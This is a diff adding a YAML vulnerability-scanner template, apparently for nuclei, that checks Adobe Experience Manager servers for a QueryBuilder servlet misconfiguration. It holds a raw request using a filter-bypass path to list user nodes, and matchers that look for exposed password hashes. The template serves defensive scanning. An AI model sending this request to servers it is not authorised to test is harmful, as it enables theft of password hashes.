@@ -1,0 +1,39 @@
+id: aem-hash-querybuilder
+name: Query hashed password via QueryBuilder Servlet
+author: DhiyaneshDk
+severity: medium
+description: AEM hased password can be queried via QueryBuilder Servlet.
+tags:
+- aem
+- misconfig
+- vuln
+- nuclei
+references:
+- https://twitter.com/AEMSecurity/status/1372392101829349376
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /bin/querybuilder.json.;%0aa.css?p.hits=full&property=rep:authorizableId&type=rep:User HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+
+    Accept-Language: en-US,en;q=0.5
+
+    Accept-Encoding: gzip, deflate
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    condition: and
+    words:
+    - '"success":true'
+    - rep:password
